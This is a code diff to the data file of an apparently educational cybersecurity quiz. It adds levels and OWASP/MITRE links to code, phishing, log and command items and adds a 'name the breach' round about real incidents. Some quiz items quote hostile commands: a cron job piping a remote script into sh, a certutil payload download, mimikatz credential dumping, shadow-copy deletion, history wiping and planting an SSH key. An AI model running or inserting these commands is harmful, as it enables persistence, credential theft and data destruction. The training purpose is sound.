@@ -92,6 +92,8 @@ const ENCODINGS = ["base64", "rot13", "hex", "reverse-base64", "binary", "caesar
 const SPOT = [
   {
     kind: "code",
+    level: 1,
+    learn: { label: "OWASP: SQL injection", url: "https://owasp.org/www-community/attacks/SQL_Injection" },
     title: "Find the vulnerable line",
     lang: "python",
     content: [
@@ -108,6 +110,8 @@ const SPOT = [
   },
   {
     kind: "code",
+    level: 1,
+    learn: { label: "OWASP: Command injection", url: "https://owasp.org/www-community/attacks/Command_Injection" },
     title: "Find the vulnerable line",
     lang: "javascript",
     content: [
@@ -125,6 +129,8 @@ const SPOT = [
   },
   {
     kind: "code",
+    level: 2,
+    learn: { label: "OWASP: Path traversal", url: "https://owasp.org/www-community/attacks/Path_Traversal" },
     title: "Find the vulnerable line",
     lang: "python",
     content: [
@@ -141,6 +147,8 @@ const SPOT = [
   },
   {
     kind: "code",
+    level: 2,
+    learn: { label: "OWASP: DOM-based XSS", url: "https://owasp.org/www-community/attacks/DOM_Based_XSS" },
     title: "Find the vulnerable line",
     lang: "javascript",
     content: [
@@ -156,6 +164,8 @@ const SPOT = [
   },
   {
     kind: "code",
+    level: 1,
+    learn: { label: "OWASP: Password storage", url: "https://cheatsheetseries.owasp.org/cheatsheets/Password_Storage_Cheat_Sheet.html" },
     title: "Spot the weakness",
     lang: "python",
     content: [
@@ -172,6 +182,8 @@ const SPOT = [
   },
   {
     kind: "code",
+    level: 1,
+    learn: { label: "OWASP: Transport layer security", url: "https://cheatsheetseries.owasp.org/cheatsheets/Transport_Layer_Security_Cheat_Sheet.html" },
     title: "Spot the weakness",
     lang: "python",
     content: [
@@ -189,6 +201,8 @@ const SPOT = [
   },
   {
     kind: "code",
+    level: 2,
+    learn: { label: "OWASP: Deserialisation", url: "https://cheatsheetseries.owasp.org/cheatsheets/Deserialization_Cheat_Sheet.html" },
     title: "Spot the weakness",
     lang: "python",
     content: [
@@ -207,6 +221,8 @@ const SPOT = [
   },
   {
     kind: "code",
+    level: 2,
+    learn: { label: "jwt.io: How JWTs work", url: "https://jwt.io/introduction" },
     title: "Spot the weakness",
     lang: "javascript",
     content: [
@@ -222,6 +238,8 @@ const SPOT = [
   },
   {
     kind: "code",
+    level: 2,
+    learn: { label: "OWASP: SSRF", url: "https://owasp.org/www-community/attacks/Server_Side_Request_Forgery" },
     title: "Spot the weakness",
     lang: "python",
     content: [
@@ -238,6 +256,8 @@ const SPOT = [
   },
   {
     kind: "phishing",
+    level: 1,
+    learn: { label: "NCSC: Phishing scams", url: "https://www.ncsc.gov.uk/collection/phishing-scams" },
     title: "Spot the phish",
     content: [
       "From: Microsoft 365 <no-reply@micros0ft-support.com>",
@@ -254,6 +274,8 @@ const SPOT = [
   },
   {
     kind: "phishing",
+    level: 1,
+    learn: { label: "MITRE ATT&CK: Impersonation", url: "https://attack.mitre.org/techniques/T1656/" },
     title: "Spot the phish",
     content: [
       "From: Sarah Collins (CFO) <sarah.collins.cfo@gmail.com>",
@@ -270,6 +292,8 @@ const SPOT = [
   },
   {
     kind: "phishing",
+    level: 2,
+    learn: { label: "MITRE ATT&CK: Impersonation", url: "https://attack.mitre.org/techniques/T1656/" },
     title: "Spot the phish",
     content: [
       "From: Accounts <accounts@yoursupplier.co.uk>",
@@ -286,6 +310,8 @@ const SPOT = [
   },
   {
     kind: "phishing",
+    level: 2,
+    learn: { label: "MITRE ATT&CK: MFA request generation", url: "https://attack.mitre.org/techniques/T1621/" },
     title: "Spot the phish",
     content: [
       "From: IT Service Desk <helpdesk@yourcompany.com>",
@@ -302,6 +328,8 @@ const SPOT = [
   },
   {
     kind: "phishing",
+    level: 1,
+    learn: { label: "NCSC: Phishing scams", url: "https://www.ncsc.gov.uk/collection/phishing-scams" },
     title: "Spot the phish",
     content: [
       "SMS from: Royal Mail",
@@ -316,6 +344,8 @@ const SPOT = [
   },
   {
     kind: "log",
+    level: 1,
+    learn: { label: "MITRE ATT&CK: Password guessing", url: "https://attack.mitre.org/techniques/T1110/001/" },
     title: "Read the logs",
     content: [
       "Mar 12 03:14:01 sshd[812]: Failed password for root from 185.220.101.4 port 51122",
@@ -331,6 +361,8 @@ const SPOT = [
   },
   {
     kind: "log",
+    level: 2,
+    learn: { label: "OWASP: Path traversal", url: "https://owasp.org/www-community/attacks/Path_Traversal" },
     title: "Read the logs",
     content: [
       "GET /index.php?page=home HTTP/1.1 200",
@@ -345,6 +377,8 @@ const SPOT = [
   },
   {
     kind: "log",
+    level: 2,
+    learn: { label: "MITRE ATT&CK: DNS as a C2 channel", url: "https://attack.mitre.org/techniques/T1071/004/" },
     title: "Read the logs",
     content: [
       "query: aGVsbG8gd29ybGQ.x7.cdn-metrics.net A",
@@ -359,6 +393,8 @@ const SPOT = [
   },
   {
     kind: "log",
+    level: 3,
+    learn: { label: "MITRE ATT&CK: Steal web session cookie", url: "https://attack.mitre.org/techniques/T1539/" },
     title: "Read the logs",
     content: [
       "09:02 UTC  j.smith  Sign-in success  London, GB      MFA: passed",
@@ -372,6 +408,8 @@ const SPOT = [
   },
   {
     kind: "command",
+    level: 1,
+    learn: { label: "MITRE ATT&CK: Unix shell", url: "https://attack.mitre.org/techniques/T1059/004/" },
     title: "What does it do?",
     content: ["$ nc -lvnp 4444"],
     question: "What is this command for?",
@@ -381,6 +419,8 @@ const SPOT = [
   },
   {
     kind: "command",
+    level: 2,
+    learn: { label: "GTFOBins", url: "https://gtfobins.github.io/" },
     title: "What does it do?",
     content: ["$ find / -perm -4000 -type f 2>/dev/null"],
     question: "Why would an attacker run this?",
@@ -390,6 +430,8 @@ const SPOT = [
   },
   {
     kind: "command",
+    level: 2,
+    learn: { label: "MITRE ATT&CK: PowerShell", url: "https://attack.mitre.org/techniques/T1059/001/" },
     title: "What does it do?",
     content: ["C:\\> powershell -nop -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoA..."],
     question: "What's the red flag?",
@@ -399,6 +441,8 @@ const SPOT = [
   },
   {
     kind: "command",
+    level: 2,
+    learn: { label: "MITRE ATT&CK: Cron persistence", url: "https://attack.mitre.org/techniques/T1053/003/" },
     title: "What does it do?",
     content: ["$ (crontab -l; echo '*/5 * * * * curl -s http://45.9.148.12/x | sh') | crontab -"],
     question: "What has this achieved?",
@@ -408,6 +452,8 @@ const SPOT = [
   },
   {
     kind: "command",
+    level: 1,
+    learn: { label: "MITRE ATT&CK: /etc/passwd and /etc/shadow", url: "https://attack.mitre.org/techniques/T1003/008/" },
     title: "What does it do?",
     content: ["$ chmod 777 /etc/shadow"],
     question: "Why is this dangerous?",
@@ -417,6 +463,8 @@ const SPOT = [
   },
   {
     kind: "command",
+    level: 1,
+    learn: { label: "MITRE ATT&CK: Credentials in files", url: "https://attack.mitre.org/techniques/T1552/001/" },
     title: "What does it do?",
     content: ["$ git log -p | grep -iE 'aws_secret|api_key|password'"],
     question: "What is this looking for?",
@@ -428,6 +476,8 @@ const SPOT = [
   // ----- More code -----
   {
     kind: "code",
+    level: 2,
+    learn: { label: "OWASP: Path traversal and file inclusion", url: "https://owasp.org/www-community/attacks/Path_Traversal" },
     title: "Spot the weakness",
     lang: "php",
     content: [
@@ -443,6 +493,8 @@ const SPOT = [
   },
   {
     kind: "code",
+    level: 2,
+    learn: { label: "OWASP: Cryptographic storage (secure randomness)", url: "https://cheatsheetseries.owasp.org/cheatsheets/Cryptographic_Storage_Cheat_Sheet.html" },
     title: "Spot the weakness",
     lang: "javascript",
     content: [
@@ -459,6 +511,8 @@ const SPOT = [
   },
   {
     kind: "code",
+    level: 3,
+    learn: { label: "OWASP: Deserialisation", url: "https://cheatsheetseries.owasp.org/cheatsheets/Deserialization_Cheat_Sheet.html" },
     title: "Find the vulnerable line",
     lang: "python",
     content: [
@@ -476,6 +530,8 @@ const SPOT = [
   },
   {
     kind: "code",
+    level: 2,
+    learn: { label: "OWASP: Unvalidated redirects", url: "https://cheatsheetseries.owasp.org/cheatsheets/Unvalidated_Redirects_and_Forwards_Cheat_Sheet.html" },
     title: "Spot the weakness",
     lang: "javascript",
     content: [
@@ -491,6 +547,8 @@ const SPOT = [
   },
   {
     kind: "code",
+    level: 3,
+    learn: { label: "MDN: How CORS works", url: "https://developer.mozilla.org/en-US/docs/Web/HTTP/CORS" },
     title: "Spot the weakness",
     lang: "javascript",
     content: [
@@ -507,6 +565,8 @@ const SPOT = [
   },
   {
     kind: "code",
+    level: 1,
+    learn: { label: "OWASP: Secrets management", url: "https://cheatsheetseries.owasp.org/cheatsheets/Secrets_Management_Cheat_Sheet.html" },
     title: "Find the vulnerable line",
     lang: "python",
     content: [
@@ -524,6 +584,8 @@ const SPOT = [
   },
   {
     kind: "code",
+    level: 2,
+    learn: { label: "OWASP: IDOR prevention", url: "https://cheatsheetseries.owasp.org/cheatsheets/Insecure_Direct_Object_Reference_Prevention_Cheat_Sheet.html" },
     title: "Spot the weakness",
     lang: "javascript",
     content: [
@@ -539,6 +601,8 @@ const SPOT = [
   },
   {
     kind: "code",
+    level: 3,
+    learn: { label: "OWASP: Mass assignment", url: "https://cheatsheetseries.owasp.org/cheatsheets/Mass_Assignment_Cheat_Sheet.html" },
     title: "Spot the weakness",
     lang: "javascript",
     content: [
@@ -554,6 +618,8 @@ const SPOT = [
   },
   {
     kind: "code",
+    level: 2,
+    learn: { label: "OWASP: Docker security", url: "https://cheatsheetseries.owasp.org/cheatsheets/Docker_Security_Cheat_Sheet.html" },
     title: "Find the vulnerable line",
     lang: "dockerfile",
     content: [
@@ -573,6 +639,8 @@ const SPOT = [
   // ----- More phishing -----
   {
     kind: "phishing",
+    level: 1,
+    learn: { label: "MITRE ATT&CK: Spearphishing link", url: "https://attack.mitre.org/techniques/T1566/002/" },
     title: "Spot the phish",
     content: [
       "From: IT Security <security@yourcompany-it.com>",
@@ -589,6 +657,8 @@ const SPOT = [
   },
   {
     kind: "phishing",
+    level: 1,
+    learn: { label: "MITRE ATT&CK: Impersonation", url: "https://attack.mitre.org/techniques/T1656/" },
     title: "Spot the phish",
     content: [
       "From: Payroll <payroll@yourcompany.com>",
@@ -604,6 +674,8 @@ const SPOT = [
   },
   {
     kind: "phishing",
+    level: 2,
+    learn: { label: "MITRE ATT&CK: Spearphishing attachment", url: "https://attack.mitre.org/techniques/T1566/001/" },
     title: "Spot the phish",
     content: [
       "From: Accounts Receivable <ar@trusted-vendor.com>",
@@ -619,6 +691,8 @@ const SPOT = [
   },
   {
     kind: "phishing",
+    level: 2,
+    learn: { label: "MITRE ATT&CK: Spearphishing voice", url: "https://attack.mitre.org/techniques/T1566/004/" },
     title: "Spot the phish",
     content: [
       "From: Norton Billing <billing.dept4471@gmail.com>",
@@ -634,6 +708,8 @@ const SPOT = [
   },
   {
     kind: "phishing",
+    level: 3,
+    learn: { label: "MITRE ATT&CK: Remote access software", url: "https://attack.mitre.org/techniques/T1219/" },
     title: "Spot the phish",
     content: [
       "Microsoft Teams · New chat",
@@ -649,6 +725,8 @@ const SPOT = [
   },
   {
     kind: "phishing",
+    level: 1,
+    learn: { label: "FTC: Gift card scams", url: "https://consumer.ftc.gov/articles/avoiding-and-reporting-gift-card-scams" },
     title: "Spot the phish",
     content: [
       "From: David Hart <david.hart.director@outlook.com>",
@@ -664,6 +742,8 @@ const SPOT = [
   },
   {
     kind: "phishing",
+    level: 1,
+    learn: { label: "NCSC: Defending against phishing", url: "https://www.ncsc.gov.uk/guidance/phishing" },
     title: "Spot the phish",
     content: [
       "From: Microsoft 365 <no-reply@yourcompany.com>",
@@ -679,6 +759,8 @@ const SPOT = [
   },
   {
     kind: "phishing",
+    level: 2,
+    learn: { label: "MITRE ATT&CK: Spearphishing link", url: "https://attack.mitre.org/techniques/T1566/002/" },
     title: "Spot the phish",
     content: [
       "From: DocuSign <dse@docusign-notify.net>",
@@ -696,6 +778,8 @@ const SPOT = [
   // ----- More logs -----
   {
     kind: "log",
+    level: 2,
+    learn: { label: "MITRE ATT&CK: Password spraying", url: "https://attack.mitre.org/techniques/T1110/003/" },
     title: "Read the logs",
     content: [
       "4625 Failed logon  user=a.jones    src=203.0.113.50",
@@ -711,6 +795,8 @@ const SPOT = [
   },
   {
     kind: "log",
+    level: 2,
+    learn: { label: "MITRE ATT&CK: Create local account", url: "https://attack.mitre.org/techniques/T1136/001/" },
     title: "Read the logs",
     content: [
       "02:13:07 4720 A user account was created: helpdesk_tmp  by: svc_backup",
@@ -724,6 +810,8 @@ const SPOT = [
   },
   {
     kind: "log",
+    level: 1,
+    learn: { label: "OWASP: SQL injection", url: "https://owasp.org/www-community/attacks/SQL_Injection" },
     title: "Read the logs",
     content: [
       "GET /products?id=1 200 \"Mozilla/5.0\"",
@@ -737,6 +825,8 @@ const SPOT = [
   },
   {
     kind: "log",
+    level: 2,
+    learn: { label: "MITRE ATT&CK: Clear Windows event logs", url: "https://attack.mitre.org/techniques/T1070/001/" },
     title: "Read the logs",
     content: [
       "03:41:12 4688 New process: powershell.exe -enc JABjAD0A...",
@@ -750,6 +840,8 @@ const SPOT = [
   },
   {
     kind: "log",
+    level: 3,
+    learn: { label: "MITRE ATT&CK: Disable cloud logs", url: "https://attack.mitre.org/techniques/T1562/008/" },
     title: "Read the logs",
     content: [
       "eventName=StopLogging        user=ci-deployer  ip=91.92.x.x",
@@ -763,6 +855,8 @@ const SPOT = [
   },
   {
     kind: "log",
+    level: 2,
+    learn: { label: "NVD: CVE-2021-44228 (Log4Shell)", url: "https://nvd.nist.gov/vuln/detail/CVE-2021-44228" },
     title: "Read the logs",
     content: [
       "GET / HTTP/1.1 404",
@@ -776,6 +870,8 @@ const SPOT = [
   },
   {
     kind: "log",
+    level: 2,
+    learn: { label: "MITRE ATT&CK: Malicious file", url: "https://attack.mitre.org/techniques/T1204/002/" },
     title: "Read the logs",
     content: [
       "WINWORD.EXE  (Invoice_Q4.docm)",
@@ -789,6 +885,8 @@ const SPOT = [
   },
   {
     kind: "log",
+    level: 3,
+    learn: { label: "MITRE ATT&CK: Kerberoasting", url: "https://attack.mitre.org/techniques/T1558/003/" },
     title: "Read the logs",
     content: [
       "4769 TGS requested  user=j.lee  service=MSSQLSvc/db01  enc=0x17",
@@ -803,6 +901,8 @@ const SPOT = [
   },
   {
     kind: "log",
+    level: 3,
+    learn: { label: "MITRE ATT&CK: Web protocols for C2", url: "https://attack.mitre.org/techniques/T1071/001/" },
     title: "Read the logs",
     content: [
       "10:00:00 10.0.3.15 -> 185.199.x.x:443  bytes=412",
@@ -819,6 +919,8 @@ const SPOT = [
   // ----- More commands -----
   {
     kind: "command",
+    level: 2,
+    learn: { label: "MITRE ATT&CK: LSASS memory", url: "https://attack.mitre.org/techniques/T1003/001/" },
     title: "What does it do?",
     content: ["mimikatz # sekurlsa::logonpasswords"],
     question: "What does this command do?",
@@ -828,6 +930,8 @@ const SPOT = [
   },
   {
     kind: "command",
+    level: 2,
+    learn: { label: "MITRE ATT&CK: Inhibit system recovery", url: "https://attack.mitre.org/techniques/T1490/" },
     title: "What does it do?",
     content: ["C:\\> vssadmin delete shadows /all /quiet"],
     question: "Why is this alarming?",
@@ -837,6 +941,8 @@ const SPOT = [
   },
   {
     kind: "command",
+    level: 1,
+    learn: { label: "MITRE ATT&CK: Network service discovery", url: "https://attack.mitre.org/techniques/T1046/" },
     title: "What does it do?",
     content: ["$ nmap -sS -p- -T4 10.0.0.0/24"],
     question: "What is this doing?",
@@ -846,6 +952,8 @@ const SPOT = [
   },
   {
     kind: "command",
+    level: 3,
+    learn: { label: "MITRE ATT&CK: Protocol tunnelling", url: "https://attack.mitre.org/techniques/T1572/" },
     title: "What does it do?",
     content: ["$ ssh -L 8080:10.0.5.20:80 user@jumpbox"],
     question: "What does this set up?",
@@ -855,6 +963,8 @@ const SPOT = [
   },
   {
     kind: "command",
+    level: 3,
+    learn: { label: "MITRE ATT&CK: Ingress tool transfer", url: "https://attack.mitre.org/techniques/T1105/" },
     title: "What does it do?",
     content: ["C:\\> certutil -urlcache -split -f http://203.0.113.9/p.exe C:\\Users\\Public\\p.exe"],
     question: "Why would this raise an alert?",
@@ -864,6 +974,8 @@ const SPOT = [
   },
   {
     kind: "command",
+    level: 1,
+    learn: { label: "MITRE ATT&CK: Clear command history", url: "https://attack.mitre.org/techniques/T1070/003/" },
     title: "What does it do?",
     content: ["$ history -c && rm -f ~/.bash_history && unset HISTFILE"],
     question: "What is the user doing?",
@@ -873,6 +985,8 @@ const SPOT = [
   },
   {
     kind: "command",
+    level: 2,
+    learn: { label: "MITRE ATT&CK: SSH authorized keys", url: "https://attack.mitre.org/techniques/T1098/004/" },
     title: "What does it do?",
     content: ["$ echo 'ssh-ed25519 AAAAC3Nz...Xq attacker@kali' >> ~/.ssh/authorized_keys"],
     question: "What has this achieved?",
@@ -882,6 +996,8 @@ const SPOT = [
   },
   {
     kind: "command",
+    level: 3,
+    learn: { label: "MITRE ATT&CK: Sudo and sudo caching", url: "https://attack.mitre.org/techniques/T1548/003/" },
     title: "What does it do?",
     content: ["$ sudo -l"],
     question: "Why might an attacker run this first?",
@@ -889,4 +1005,97 @@ const SPOT = [
     answer: 1,
     explain: "It's privilege-escalation recon. Entries like (ALL) NOPASSWD: /usr/bin/vim or /usr/bin/find are a one-liner away from a root shell (see GTFOBins).",
   },
+];
+
+// ----- Difficulty -----
+// Ports not listed in EASY or HARD are medium.
+const PORT_EASY = [21, 22, 23, 25, 53, 80, 110, 143, 443, 445, 3306, 3389, 8080];
+const PORT_HARD = [20, 67, 179, 873, 1080, 1521, 1812, 1883, 2181, 2375, 3268, 5060, 5353, 5355,
+  5601, 5672, 5985, 6443, 9090, 9092, 9200, 10250, 11211];
+const portLevel = (p) => (PORT_EASY.includes(p) ? 1 : PORT_HARD.includes(p) ? 3 : 2);
+
+// Encodings by level (decode round).
+const ENCODING_LEVELS = {
+  1: ["base64", "rot13"],
+  2: ["hex", "binary"],
+  3: ["reverse-base64", "caesar"],
+};
+// Phrases are levelled by length: short = easy, long = hard.
+const phraseLevel = (p) => (p.length <= 13 ? 1 : p.length <= 19 ? 2 : 3);
+
+const ENCODING_LEARN = {
+  "base64": "Base64",
+  "rot13": "ROT13",
+  "hex": "Hexadecimal",
+  "binary": "ASCII",
+  "reverse-base64": "Base64",
+  "caesar": "Caesar cipher",
+};
+
+// ----- Round 4: Name the breach -----
+// Clues go from vague to specific. Answers are matched loosely (case,
+// spaces and punctuation ignored). learn = Wikipedia search term.
+const BREACHES = [
+  { level: 1, name: "WannaCry", answers: ["wannacry", "wannacrypt", "wcry", "wanna cry", "wannacrypt0r"], learn: "WannaCry ransomware attack",
+    clues: ["2017. Hit hospitals across the NHS and forced appointments to be cancelled.", "Ransomware worm that spread on its own using a leaked NSA exploit (EternalBlue).", "Stopped when a researcher registered an odd 'kill switch' domain."] },
+  { level: 1, name: "Heartbleed", answers: ["heartbleed", "heart bleed"], learn: "Heartbleed",
+    clues: ["2014. A bug that let attackers read chunks of a server's memory, 64KB at a time.", "Lived in a hugely popular open-source TLS library: OpenSSL.", "Had its own logo: a bleeding heart."] },
+  { level: 1, name: "Log4Shell", answers: ["log4shell", "log4j", "log 4 shell", "log4j2"], learn: "Log4Shell",
+    clues: ["December 2021. A CVSS 10 that ruined many people's Christmas.", "Just getting a server to log a string could lead to remote code execution.", "The string started with ${jndi:ldap://...} and the library was Java's most popular logger."] },
+  { level: 1, name: "Equifax", answers: ["equifax", "equifax breach"], learn: "2017 Equifax data breach",
+    clues: ["2017. Personal data of around 147 million people exposed.", "Attackers got in through an unpatched Apache Struts web framework.", "A US credit reporting agency, one of the big three."] },
+  { level: 1, name: "SolarWinds", answers: ["solarwinds", "solar winds", "sunburst", "orion"], learn: "2020 United States federal government data breach",
+    clues: ["Discovered December 2020. US government departments were among the victims.", "A supply-chain attack: a trojanised software update was signed and shipped to around 18,000 customers.", "The backdoor was called SUNBURST, hidden in the Orion IT monitoring platform."] },
+  { level: 1, name: "Colonial Pipeline", answers: ["colonial pipeline", "colonial", "darkside"], learn: "Colonial Pipeline ransomware attack",
+    clues: ["May 2021. Fuel shortages and panic buying on the US East Coast.", "Ransomware via a compromised VPN account with no MFA.", "The company paid around $4.4m in bitcoin, and the FBI later recovered some of it."] },
+  { level: 1, name: "Stuxnet", answers: ["stuxnet"], learn: "Stuxnet",
+    clues: ["Discovered 2010. Widely called the first true cyber weapon.", "Used four Windows zero-days and spread by USB stick.", "Sabotaged Iranian uranium centrifuges by tampering with Siemens PLCs."] },
+  { level: 1, name: "ILOVEYOU", answers: ["iloveyou", "i love you", "love bug", "lovebug", "love letter"], learn: "ILOVEYOU",
+    clues: ["May 2000. Infected tens of millions of Windows PCs in days.", "Spread by email to everyone in the victim's Outlook address book.", "The attachment was LOVE-LETTER-FOR-YOU.TXT.vbs."] },
+  { level: 1, name: "CrowdStrike outage", answers: ["crowdstrike", "crowd strike", "falcon", "crowdstrike outage"], learn: "2024 CrowdStrike-related IT outages",
+    clues: ["July 2024. Not an attack, but one of the biggest IT outages ever.", "Around 8.5 million Windows machines got stuck on the blue screen of death.", "Caused by a faulty content update to a popular EDR sensor called Falcon."] },
+  { level: 1, name: "M&S cyberattack", answers: ["m&s", "ms", "marks and spencer", "marks & spencer", "marks spencer", "scattered spider"], learn: "Marks & Spencer",
+    clues: ["Spring 2025. A UK high-street favourite stopped taking online orders for weeks.", "Attackers reportedly social-engineered an IT help desk to get in.", "Linked to Scattered Spider. The retailer estimated a hit of around £300m."] },
+  { level: 1, name: "Yahoo", answers: ["yahoo", "yahoo breach", "yahoo breaches"], learn: "Yahoo data breaches",
+    clues: ["Disclosed 2016, but the breaches happened in 2013 and 2014.", "Eventually confirmed that every single account was affected: 3 billion.", "The disclosure knocked about $350m off the company's sale price to Verizon."] },
+
+  { level: 2, name: "NotPetya", answers: ["notpetya", "not petya", "petya", "nyetya", "expetr"], learn: "2017 cyberattacks on Ukraine",
+    clues: ["June 2017. Caused an estimated $10bn of damage worldwide.", "Looked like ransomware, but was really a wiper: paying couldn't get your files back.", "Spread through a hijacked update to Ukrainian accounting software, M.E.Doc. Maersk was hit hard."] },
+  { level: 2, name: "Mirai", answers: ["mirai", "mirai botnet"], learn: "Mirai (malware)",
+    clues: ["2016. A botnet that took down much of the internet on the US East Coast for a day.", "Built from cameras and routers logging in with default passwords over Telnet.", "Took down the DNS provider Dyn. Named after a Japanese anime."] },
+  { level: 2, name: "MOVEit", answers: ["moveit", "move it", "moveit transfer", "cl0p", "clop"], learn: "2023 MOVEit data breach",
+    clues: ["2023. Thousands of organisations hit, including the BBC, BA and Boots payroll data.", "A SQL injection zero-day in a managed file transfer product.", "Mass-exploited by the Cl0p gang against Progress Software's product."] },
+  { level: 2, name: "Sony Pictures hack", answers: ["sony", "sony pictures", "sony hack", "sony pictures hack", "guardians of peace"], learn: "2014 Sony Pictures hack",
+    clues: ["2014. Unreleased films, emails and salary data leaked online.", "Hackers called themselves the 'Guardians of Peace' and used a disk wiper.", "Attributed to North Korea over a comedy film called The Interview."] },
+  { level: 2, name: "EternalBlue", answers: ["eternalblue", "eternal blue", "ms17-010", "ms17010"], learn: "EternalBlue",
+    clues: ["Developed by an intelligence agency, then leaked in 2017.", "Exploits a flaw in Microsoft's SMBv1 implementation (MS17-010).", "Leaked by the Shadow Brokers, and later powered WannaCry and NotPetya."] },
+  { level: 2, name: "Shellshock", answers: ["shellshock", "shell shock", "bashdoor", "bash bug"], learn: "Shellshock (software bug)",
+    clues: ["2014. A bug that had been sitting in a core Unix tool for about 25 years.", "Function definitions in environment variables kept executing whatever came after them.", "Affected the Bash shell. Exploited via CGI scripts on web servers."] },
+  { level: 2, name: "Meltdown", answers: ["meltdown", "spectre", "meltdown and spectre"], learn: "Meltdown (security vulnerability)",
+    clues: ["Disclosed January 2018. A hardware flaw, not a software one.", "Abused speculative execution to read kernel memory from user space.", "Mostly affected Intel CPUs, and was announced alongside its sibling, Spectre."] },
+  { level: 2, name: "XZ Utils backdoor", answers: ["xz", "xz utils", "xz backdoor", "liblzma", "xzutils"], learn: "XZ Utils backdoor",
+    clues: ["March 2024. Caught days before it landed in major Linux distributions.", "A patient attacker spent about two years building trust as an open-source maintainer.", "Spotted by a Microsoft engineer because SSH logins were 500ms slower. Hidden in a compression library."] },
+  { level: 2, name: "LastPass", answers: ["lastpass", "last pass"], learn: "LastPass",
+    clues: ["2022. A breach at a company whose whole product is keeping secrets.", "Attackers got in through a DevOps engineer's home computer via a vulnerable media server.", "Encrypted customer password vaults were stolen."] },
+  { level: 2, name: "Twitter 2020 hack", answers: ["twitter", "twitter hack", "twitter bitcoin scam", "twitter 2020"], learn: "2020 Twitter account hijacking",
+    clues: ["July 2020. Verified accounts of Obama, Biden, Musk and Apple all posted the same thing.", "Staff were phone-phished into giving up access to an internal admin tool.", "The tweets promised to double any bitcoin you sent."] },
+  { level: 2, name: "TalkTalk", answers: ["talktalk", "talk talk"], learn: "TalkTalk Group",
+    clues: ["2015. A UK telecoms provider lost data on about 157,000 customers.", "A basic SQL injection on a legacy web page, carried out by teenagers.", "The ICO fined the company a then-record £400,000."] },
+  { level: 2, name: "Ashley Madison", answers: ["ashley madison", "ashleymadison", "impact team"], learn: "Ashley Madison data breach",
+    clues: ["2015. User data from a very sensitive website was dumped online.", "The 'Impact Team' threatened to leak everything unless the site shut down.", "A dating site for people looking to have affairs."] },
+
+  { level: 3, name: "Morris worm", answers: ["morris", "morris worm", "internet worm", "great worm"], learn: "Morris worm",
+    clues: ["1988. Slowed a big chunk of the early internet to a crawl.", "Exploited sendmail, fingerd and weak passwords, and reinfected machines far too often.", "Its author, a Cornell grad student, became the first person convicted under the US CFAA."] },
+  { level: 3, name: "Kaseya VSA attack", answers: ["kaseya", "kaseya vsa", "revil", "sodinokibi"], learn: "Kaseya VSA ransomware attack",
+    clues: ["July 2021, over a US holiday weekend.", "Ransomware pushed through an IT management tool to managed service providers, then on to their customers.", "REvil demanded $70m for a universal decryptor. Swedish Co-op stores had to close."] },
+  { level: 3, name: "Code Red", answers: ["code red", "codered", "code red worm"], learn: "Code Red (computer worm)",
+    clues: ["July 2001. Infected around 359,000 servers in a single day.", "Exploited a buffer overflow in Microsoft IIS web servers.", "Defaced pages with 'Hacked By Chinese!' and was named after a fizzy drink."] },
+  { level: 3, name: "Conficker", answers: ["conficker", "downadup", "kido"], learn: "Conficker",
+    clues: ["Late 2008. Infected millions of computers in government, military and businesses.", "Exploited MS08-067 and generated thousands of new rendezvous domains every day.", "Triggered an industry 'Cabal' working group. Also known as Downadup."] },
+  { level: 3, name: "British Library attack", answers: ["british library", "rhysida", "the british library"], learn: "British Library",
+    clues: ["October 2023. A UK national institution's catalogue and website went dark for months.", "Ransomware gang Rhysida auctioned around 600GB of stolen data.", "The library said recovery would take around £6–7m of its reserves."] },
+  { level: 3, name: "OPM breach", answers: ["opm", "office of personnel management", "opm breach"], learn: "Office of Personnel Management data breach",
+    clues: ["Disclosed 2015. Considered one of the worst US government breaches ever.", "Security clearance background checks for about 22 million people were taken.", "Included 5.6 million sets of fingerprints, from the US federal HR agency."] },
+  { level: 3, name: "Bangladesh Bank heist", answers: ["bangladesh bank", "bangladesh", "bangladesh bank heist", "swift heist"], learn: "Bangladesh Bank robbery",
+    clues: ["February 2016. Attackers tried to steal nearly $1 billion.", "Fraudulent SWIFT payment messages were sent to the New York Fed.", "Most transfers were blocked partly because one recipient's name contained a spelling mistake ('fandation')."] },
 ];
